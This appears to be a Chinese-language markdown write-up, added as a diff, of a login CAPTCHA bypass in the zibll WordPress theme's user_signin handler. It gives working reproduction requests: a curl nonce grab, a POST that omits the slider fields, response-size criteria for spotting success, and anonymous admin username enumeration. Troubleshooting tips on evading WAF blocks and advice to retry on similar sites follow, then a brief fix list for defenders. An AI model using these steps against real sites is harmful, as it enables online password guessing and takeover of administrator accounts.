@@ -1,0 +1,100 @@
+# WordPress + 子比主题 zibll 9.1 登录人机校验穿透（user_signin）
+
+## 0. 指纹与前提
+- WordPress（本例 7.1.3）+ 子比主题 zibll 9.1；`/wp-login.php` 全量 302 到主题登录页 `/user-sign/`。
+- 版本锚点：`GET /feed/` → `<generator>https://wordpress.org/?v=<ver>`；主题 `style.css` → `Version: 9.1`。
+- 零账号。只需一次匿名 GET 取 `PHPSESSID` 与页面内联 `_wpnonce`。
+- `curl -sk --noproxy '*'` 直连（走代理易被改写/挑战页污染）。
+
+## 1. 漏洞
+登录页表单声明：
+```html
+<input type="hidden" id="_wpnonce" name="_wpnonce" value="6758b37684" />
+<input machine-verification="slider" type="hidden" name="captcha_mode" value="slider">
+```
+即宣称必须先过滑块。但服务端 `user_signin` 处理器只校验 **`_wpnonce` + 同会话 `PHPSESSID`**，
+`captcha_mode` / `captch` 等滑块字段可整段省略，请求直接进入真实口令比对分支。
+
+## 2. 复现步骤
+
+### 步骤 1：取会话与 nonce
+```bash
+curl -sk --noproxy '*' -c c.jar "https://<HOST>/user-sign/?tab=signin" -o s.html -w '%{http_code} %{size_download}\n'
+# => 200 41813
+grep -oE 'id="_wpnonce" name="_wpnonce" value="[a-z0-9]+"' s.html | head -1
+# => value="6758b37684"
+```
+
+### 步骤 2：不带任何滑块字段提交登录
+```
+POST /wp-admin/admin-ajax.php HTTP/1.1
+Host: <HOST>
+X-Requested-With: XMLHttpRequest
+Referer: https://<HOST>/user-sign/?tab=signin
+Cookie: PHPSESSID=<步骤1>
+Content-Type: application/x-www-form-urlencoded
+
+action=user_signin&username=<admin_slug>&password=<明知错误的口令>&remember=forever&_wpnonce=6758b37684
+```
+```
+HTTP/2 200 / 62B
+{"error":1,"msg":"账号或密码错误"}
+```
+→ 已进入口令比对分支。
+
+### 步骤 3：阴性对照（证明闸门是 nonce/会话，不是口令）
+```
+POST /wp-admin/admin-ajax.php HTTP/1.1
+Host: <HOST>
+Referer: https://<HOST>/user-sign/?tab=signup
+Cookie: PHPSESSID=<同会话>
+
+action=user_signup&name=probe9461&email=probe9461@example.com&password2=Zx9!probe9461Aa&captcha_type=email&captch=000000&_wpnonce=6758b37684
+```
+```
+HTTP/2 200 / 98B
+{"error":1,"msg":"环境异常，请刷新后重新提交"}
+```
+两种响应在体长与文案上明确二分：**62B = 进入口令比对；98B = 被人机/会话校验拦下**。
+
+### 步骤 4：用户名枚举（配合口令验证）
+```
+GET /wp-json/wp/v2/users?per_page=100 HTTP/1.1
+Host: <HOST>
+```
+```
+HTTP/2 200 / 724B
+x-wp-total: 1
+[{"id":1,"name":"<slug>","slug":"<slug>","link":"https://<HOST>/author/1/",...}]
+```
+
+## 3. 判据
+| 现象 | 含义 |
+|---|---|
+| 200 / 62B `{"error":1,"msg":"账号或密码错误"}` | 滑块闸门被穿透，进入口令比对（漏洞成立） |
+| 200 / 98B `{"error":1,"msg":"环境异常，请刷新后重新提交"}` | 缺 nonce/会话或被拦截（阴性） |
+| 401/403 或挑战页 | 前置 WAF/CF 层拦截，需换出口 |
+
+注意：62/98 字节是与主题版本相关的经验值，换目标必须先分别取两种基线，不要只看 HTTP 码。
+
+## 4. 影响
+- 站点把滑块+邮箱验证码当作后台登录唯一自动化防护，该层被「一次 GET + nonce 复述」完全穿透后，管理员账号只剩口令强度一道防线，可无浏览器、无 OCR、无轨迹模拟地在线口令验证。
+- 管理员用户名可由 `/wp-json/wp/v2/users` 匿名枚举，无需猜用户名。
+- 未测部分（不作断言）：是否无失败计数/无锁定、可无限次喷洒。
+
+## 5. 历史误判纠偏（重要）
+早前曾判定「滑块机验在口令比对之前硬执行，无论是否带 slider/nonce/Referer 一律先返回环境异常」。
+实测推翻：闸门是 **nonce + 同会话**，滑块字段可整段省略。以后遇到同族站点，先补齐 nonce+会话再判，
+不要因为一次「环境异常」就放弃。
+
+## 6. 失败排查
+- 恒回 98B：cookie jar 过期、nonce 取值正则没匹配上（换 `grep -oE 'name="_wpnonce" value="[^"]+"'`）、或 `_wpnonce` 属于其它 action。
+- 缺 `Referer` / `X-Requested-With`：部分实例会一并校验来源。
+- `/user-sign/` 404：不是 zibll 接管登录，改走原生 WP 面。
+- 用 POST 打 `/user-sign/` 而不是 `/wp-admin/admin-ajax.php`：不会进 ajax 分支，无效。
+
+## 7. 修复要点（供防守方）
+1) 服务端在 `user_signin` 内强制校验一次性滑块票据（绑定会话 + 服务端 challenge id），缺失即拒绝，不接受字段缺省形态；
+2) 票据一次性 + 短有效期 + 绑定 IP/会话；
+3) 对 `user_signin` 增加按账号 + 按来源的失败计数与递增延迟；
+4) 关闭 `/wp-json/wp/v2/users` 匿名列表，避免管理员登录名可枚举。
